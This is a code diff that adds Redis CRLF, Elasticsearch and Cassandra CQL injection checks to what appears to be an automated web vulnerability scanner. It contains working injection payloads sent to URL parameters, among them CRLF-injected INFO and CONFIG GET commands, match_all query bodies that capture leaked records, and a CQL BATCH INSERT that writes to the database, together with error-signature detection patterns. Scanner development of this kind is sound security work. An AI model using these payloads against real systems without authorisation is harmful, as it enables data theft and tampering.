@@ -284,6 +284,18 @@ class NoSQLScanner:
                 severity="medium",
             ))
 
+        # Step 6: Redis CRLF command injection (via SSRF or direct params)
+        redis_results = await self._test_redis_injection(url, params, session)
+        results.extend(redis_results)
+
+        # Step 7: Elasticsearch query injection
+        es_results = await self._test_elasticsearch_injection(url, params, session, html_body, headers)
+        results.extend(es_results)
+
+        # Step 8: Cassandra CQL injection
+        cql_results = await self._test_cassandra_cql(url, params, session, html_body, headers)
+        results.extend(cql_results)
+
         if results:
             logger.info(f"[NoSQL] Found {len(results)} NoSQL injection issues on {url[:60]}")
 
@@ -993,3 +1005,337 @@ class NoSQLScanner:
             await asyncio.sleep(0.1)
 
         return extracted
+
+    # ──────────────────────────────────────────────────────────
+    # Redis CRLF command injection
+    # ──────────────────────────────────────────────────────────
+
+    REDIS_ERROR_PATTERNS = [
+        re.compile(r'WRONGTYPE Operation', re.I),
+        re.compile(r'ERR\s+unknown\s+command', re.I),
+        re.compile(r'ERR\s+wrong\s+number\s+of\s+arguments', re.I),
+        re.compile(r'NOAUTH\s+Authentication', re.I),
+        re.compile(r'MOVED\s+\d+\s+', re.I),
+        re.compile(r'-ERR\s+', re.I),
+        re.compile(r'\+OK\r?\n', re.I),
+        re.compile(r'\$\d+\r?\n', re.I),  # Redis bulk string response
+        re.compile(r'\*\d+\r?\n', re.I),  # Redis array response
+        re.compile(r'redis_version:', re.I),
+    ]
+
+    async def _test_redis_injection(
+        self, url: str, params: Dict, session: aiohttp.ClientSession,
+    ) -> List[NoSQLResult]:
+        """Test for Redis CRLF command injection.
+        
+        Redis uses a line-based protocol (RESP). If user input reaches a
+        Redis connection without sanitization, CRLF injection can execute
+        arbitrary Redis commands (INFO, CONFIG SET, SLAVEOF, etc.).
+        
+        Common vector: SSRF-to-Redis or apps that build Redis commands
+        from user input (key names, pub/sub channels, Lua scripts).
+        """
+        results: List[NoSQLResult] = []
+
+        redis_payloads = [
+            # CRLF to inject INFO command (returns redis_version if vulnerable)
+            ("redis_info", "%0d%0aINFO%0d%0a"),
+            ("redis_info_raw", "\r\nINFO\r\n"),
+            # CONFIG GET to probe for Redis configuration
+            ("redis_config", "%0d%0aCONFIG%20GET%20*%0d%0a"),
+            # PING — simplest probe, returns +PONG
+            ("redis_ping", "%0d%0aPING%0d%0a"),
+            # Null-byte delimited
+            ("redis_null", "%00\r\nPING\r\n"),
+        ]
+
+        parsed = urlparse(url)
+        base_params = parse_qs(parsed.query, keep_blank_values=True)
+
+        for pname in list(params.keys())[:self.max_params]:
+            for payload_name, payload in redis_payloads:
+                try:
+                    test_params = {k: (v[0] if isinstance(v, list) else v)
+                                   for k, v in base_params.items()}
+                    test_params[pname] = payload
+                    test_url = urlunparse((
+                        parsed.scheme, parsed.netloc, parsed.path,
+                        parsed.params, urlencode(test_params, safe='%'),
+                        parsed.fragment,
+                    ))
+
+                    async with self._semaphore:
+                        async with session.get(
+                            test_url, ssl=False,
+                            timeout=aiohttp.ClientTimeout(total=self.timeout),
+                        ) as resp:
+                            body = await resp.text(errors='replace')
+
+                    for pat in self.REDIS_ERROR_PATTERNS:
+                        if pat.search(body):
+                            results.append(NoSQLResult(
+                                url=url,
+                                parameter=pname,
+                                vulnerable=True,
+                                nosql_type="command_injection",
+                                dbms="redis",
+                                payload_used=f"{pname}={payload_name}",
+                                evidence=f"Redis signature: {pat.pattern} matched in response",
+                                confidence=0.70,
+                                injection_point="url",
+                                severity="critical",
+                            ))
+                            logger.warning(f"[NoSQL][Redis] CRLF injection via '{pname}' @ {url}")
+                            return results  # One finding enough
+
+                except Exception as e:
+                    logger.debug(f"[NoSQL][Redis] Error: {e}")
+                    continue
+
+        return results
+
+    # ──────────────────────────────────────────────────────────
+    # Elasticsearch query injection
+    # ──────────────────────────────────────────────────────────
+
+    ES_ERROR_PATTERNS = [
+        re.compile(r'SearchParseException', re.I),
+        re.compile(r'QueryParsingException', re.I),
+        re.compile(r'ElasticsearchException', re.I),
+        re.compile(r'query_shard_exception', re.I),
+        re.compile(r'parsing_exception', re.I),
+        re.compile(r'"type"\s*:\s*"search_phase_execution_exception"', re.I),
+        re.compile(r'all shards failed', re.I),
+        re.compile(r'"error"\s*:\s*\{[^}]*"root_cause"', re.I),
+        re.compile(r'org\.elasticsearch', re.I),
+        re.compile(r'"_index"\s*:', re.I),  # Indicates ES JSON response
+        re.compile(r'"_source"\s*:', re.I),
+        re.compile(r'"hits"\s*:\s*\{', re.I),
+    ]
+
+    async def _test_elasticsearch_injection(
+        self, url: str, params: Dict, session: aiohttp.ClientSession,
+        body: str = "", headers: Dict = None,
+    ) -> List[NoSQLResult]:
+        """Test for Elasticsearch query injection.
+        
+        If user input is interpolated into ES query DSL (match, bool,
+        query_string, script), an attacker can:
+        - Escape string context and inject operators (AND/OR/NOT)
+        - Use query_string wildcards to dump data (*)
+        - Use script fields for RCE (if scripting enabled)
+        - Access _search, _msearch, _all endpoints
+        """
+        results: List[NoSQLResult] = []
+
+        # Check if ES is likely based on response patterns
+        is_es = False
+        if body:
+            for pat in self.ES_ERROR_PATTERNS:
+                if pat.search(body):
+                    is_es = True
+                    break
+
+        es_payloads = [
+            # Lucene query syntax escape — wildcard to match everything
+            ("es_wildcard", "*"),
+            # Boolean query injection
+            ("es_boolean", "test\" OR \"1\"=\"1"),
+            # query_string injection
+            ("es_query_string", "test\" AND _exists_:_id AND \"1\"=\"1"),
+            # Script injection (Painless / Groovy)
+            ("es_script", '{"script_fields":{"test":{"script":"1+1"}}}'),
+            # _all field query
+            ("es_all_field", "_all:*"),
+            # Range query escape
+            ("es_range", "[* TO *]"),
+        ]
+
+        parsed = urlparse(url)
+        base_params = parse_qs(parsed.query, keep_blank_values=True)
+
+        # Search-like parameters are higher priority
+        search_params = {'q', 'query', 'search', 'keyword', 'term', 'filter',
+                        'text', 'find', 's', 'search_query', 'keywords'}
+
+        sorted_params = sorted(
+            params.keys(),
+            key=lambda p: 0 if p.lower() in search_params else 1,
+        )
+
+        for pname in sorted_params[:self.max_params]:
+            for payload_name, payload in es_payloads:
+                try:
+                    test_params = {k: (v[0] if isinstance(v, list) else v)
+                                   for k, v in base_params.items()}
+                    test_params[pname] = payload
+                    test_url = urlunparse((
+                        parsed.scheme, parsed.netloc, parsed.path,
+                        parsed.params, urlencode(test_params),
+                        parsed.fragment,
+                    ))
+
+                    async with self._semaphore:
+                        async with session.get(
+                            test_url, ssl=False,
+                            timeout=aiohttp.ClientTimeout(total=self.timeout),
+                        ) as resp:
+                            resp_body = await resp.text(errors='replace')
+
+                    for pat in self.ES_ERROR_PATTERNS:
+                        if pat.search(resp_body):
+                            # Determine if it's a data-leak or error-based finding
+                            is_data = bool(re.search(r'"_source"\s*:', resp_body) or
+                                          re.search(r'"hits"\s*:\s*\{', resp_body))
+                            results.append(NoSQLResult(
+                                url=url,
+                                parameter=pname,
+                                vulnerable=True,
+                                nosql_type="query_injection" if is_data else "error",
+                                dbms="elasticsearch",
+                                payload_used=f"{pname}={payload_name}",
+                                evidence=f"ES signature: {pat.pattern}",
+                                data_leaked=resp_body[:500] if is_data else "",
+                                confidence=0.75 if is_data else 0.55,
+                                injection_point="url",
+                                severity="critical" if is_data else "high",
+                            ))
+                            logger.warning(f"[NoSQL][ES] Query injection via '{pname}' @ {url}")
+                            return results
+
+                except Exception as e:
+                    logger.debug(f"[NoSQL][ES] Error: {e}")
+                    continue
+
+        # Also try POST body with ES query DSL
+        es_body_payloads = [
+            ("es_match_all", '{"query":{"match_all":{}}}'),
+            ("es_bool_inject", '{"query":{"bool":{"must":[{"match_all":{}}]}}}'),
+        ]
+
+        for payload_name, payload in es_body_payloads:
+            try:
+                async with self._semaphore:
+                    async with session.post(
+                        url, data=payload, ssl=False,
+                        headers={"Content-Type": "application/json"},
+                        timeout=aiohttp.ClientTimeout(total=self.timeout),
+                    ) as resp:
+                        resp_body = await resp.text(errors='replace')
+
+                for pat in self.ES_ERROR_PATTERNS:
+                    if pat.search(resp_body):
+                        is_data = bool(re.search(r'"_source"\s*:', resp_body) or
+                                      re.search(r'"hits"\s*:\s*\{', resp_body))
+                        results.append(NoSQLResult(
+                            url=url,
+                            parameter="(json_body)",
+                            vulnerable=True,
+                            nosql_type="query_injection" if is_data else "error",
+                            dbms="elasticsearch",
+                            payload_used=payload_name,
+                            evidence=f"ES response to JSON query DSL",
+                            data_leaked=resp_body[:500] if is_data else "",
+                            confidence=0.80 if is_data else 0.60,
+                            injection_point="json_body",
+                            severity="critical" if is_data else "high",
+                        ))
+                        return results
+
+            except Exception as e:
+                logger.debug(f"[NoSQL][ES] POST error: {e}")
+                continue
+
+        return results
+
+    # ──────────────────────────────────────────────────────────
+    # Cassandra CQL injection
+    # ──────────────────────────────────────────────────────────
+
+    CQL_ERROR_PATTERNS = [
+        re.compile(r'SyntaxException', re.I),
+        re.compile(r'InvalidQueryException', re.I),
+        re.compile(r'com\.datastax', re.I),
+        re.compile(r'org\.apache\.cassandra', re.I),
+        re.compile(r'ConfigurationException', re.I),
+        re.compile(r'cassandra\.cluster', re.I),
+        re.compile(r'NoHostAvailable', re.I),
+        re.compile(r'cql.*error', re.I),
+        re.compile(r'line \d+:\d+.*mismatched input', re.I),  # CQL parse error
+        re.compile(r'no viable alternative at input', re.I),
+    ]
+
+    async def _test_cassandra_cql(
+        self, url: str, params: Dict, session: aiohttp.ClientSession,
+        body: str = "", headers: Dict = None,
+    ) -> List[NoSQLResult]:
+        """Test for Cassandra CQL injection.
+        
+        CQL is similar to SQL but lacks subqueries, JOINs, and many
+        SQL functions. Injection vectors:
+        - String escape: ' OR ''='
+        - ALLOW FILTERING bypass
+        - Batch statement injection
+        - Token() function abuse for partition key enumeration
+        """
+        results: List[NoSQLResult] = []
+
+        cql_payloads = [
+            # Single-quote string escape
+            ("cql_quote", "test' OR ''='"),
+            # Double single-quote (CQL escape)
+            ("cql_escape", "test'' OR 1=1--"),
+            # ALLOW FILTERING injection
+            ("cql_filter", "test' ALLOW FILTERING--"),
+            # Batch injection
+            ("cql_batch", "test'; BEGIN BATCH INSERT INTO test (id) VALUES ('x') APPLY BATCH;--"),
+            # token() function for partition key enum
+            ("cql_token", "test' AND token(id) > token('') ALLOW FILTERING--"),
+            # Type casting probe (Cassandra-specific error messages)
+            ("cql_typecast", "test' AND id = (int)'0'--"),
+        ]
+
+        parsed = urlparse(url)
+        base_params = parse_qs(parsed.query, keep_blank_values=True)
+
+        for pname in list(params.keys())[:self.max_params]:
+            for payload_name, payload in cql_payloads:
+                try:
+                    test_params = {k: (v[0] if isinstance(v, list) else v)
+                                   for k, v in base_params.items()}
+                    test_params[pname] = payload
+                    test_url = urlunparse((
+                        parsed.scheme, parsed.netloc, parsed.path,
+                        parsed.params, urlencode(test_params),
+                        parsed.fragment,
+                    ))
+
+                    async with self._semaphore:
+                        async with session.get(
+                            test_url, ssl=False,
+                            timeout=aiohttp.ClientTimeout(total=self.timeout),
+                        ) as resp:
+                            resp_body = await resp.text(errors='replace')
+
+                    for pat in self.CQL_ERROR_PATTERNS:
+                        if pat.search(resp_body):
+                            results.append(NoSQLResult(
+                                url=url,
+                                parameter=pname,
+                                vulnerable=True,
+                                nosql_type="cql_injection",
+                                dbms="cassandra",
+                                payload_used=f"{pname}={payload_name}",
+                                evidence=f"CQL signature: {pat.pattern}",
+                                confidence=0.65,
+                                injection_point="url",
+                                severity="high",
+                            ))
+                            logger.warning(f"[NoSQL][CQL] Injection via '{pname}' @ {url}")
+                            return results
+
+                except Exception as e:
+                    logger.debug(f"[NoSQL][CQL] Error: {e}")
+                    continue
+
+        return results
